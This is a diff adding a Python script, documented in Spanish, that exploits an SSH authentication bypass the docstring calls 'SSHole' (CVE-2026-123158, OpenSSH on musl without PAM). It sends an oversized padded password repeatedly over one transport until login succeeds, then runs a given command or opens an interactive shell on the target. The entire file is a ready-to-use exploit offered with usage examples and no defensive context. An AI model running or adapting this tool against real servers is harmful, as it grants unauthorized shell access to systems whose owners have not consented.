@@ -1,0 +1,94 @@
+#!/usr/bin/env python3
+"""ssh-retry — auth SSH con reintento del MISMO password en el MISMO transporte.
+
+Caso de uso: bypass tipo SSHole (CVE-2026-123158, OpenSSH+musl sin PAM), donde
+el 1er intento siempre falla y el 2do entra porque pick_salt() ya cacheó la sal.
+Password de 257-1024 bytes (uso típico: -l 300).
+
+Uso:
+  ssh-retry [-n INTENTOS] [-p PASS | -f ARCHIVO | -l LARGO] [-u USER] HOST [comando]
+  ssh-retry -l 300 -u alpine <TARGET_IP> 'id; hostname'
+  ssh-retry -l 300 -u alpine <TARGET_IP>          # shell interactiva
+
+rc: 0 autenticado, 1 denegado, 2 error de uso.
+"""
+import argparse
+import select
+import sys
+import time
+
+import paramiko
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("-n", "--tries", type=int, default=6)
+    ap.add_argument("-p", "--password")
+    ap.add_argument("-f", "--pwfile")
+    ap.add_argument("-l", "--len", type=int)
+    ap.add_argument("-u", "--user", default="root")
+    ap.add_argument("host")
+    ap.add_argument("cmd", nargs=argparse.REMAINDER)
+    a = ap.parse_args()
+
+    pw = a.password
+    if a.pwfile:
+        pw = open(a.pwfile).read().rstrip("\n")
+    if a.len:
+        pw = "A" * a.len
+    if not pw:
+        print("sin password (-p/-f/-l)", file=sys.stderr)
+        return 2
+
+    t = paramiko.Transport((a.host, 22))
+    t.start_client(timeout=15)
+    ok = False
+    try:
+        for i in range(1, a.tries + 1):
+            try:
+                t.auth_password(a.user, pw)
+                print(f"[+] auth ok intento {i}", file=sys.stderr)
+                ok = True
+                break
+            except paramiko.AuthenticationException:
+                print(f"[-] intento {i} denegado", file=sys.stderr)
+                time.sleep(0.3)
+        if not ok:
+            return 1
+        if a.cmd:
+            ch = t.open_session()
+            ch.exec_command(" ".join(a.cmd))
+            while True:
+                r, _, _ = select.select([ch], [], [], 120)
+                if not r:
+                    break
+                d = ch.recv(65536)
+                if not d:
+                    break
+                sys.stdout.buffer.write(d)
+                sys.stdout.flush()
+            ch.close()
+        else:
+            ch = t.open_session()
+            ch.get_pty()
+            ch.invoke_shell()
+            while True:
+                r, _, _ = select.select([ch, sys.stdin], [], [], 900)
+                if ch in r:
+                    d = ch.recv(65536)
+                    if not d:
+                        break
+                    sys.stdout.buffer.write(d)
+                    sys.stdout.flush()
+                if sys.stdin in r:
+                    ch.sendall(sys.stdin.buffer.readline())
+    finally:
+        try:
+            t.close()
+        except Exception:
+            pass
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
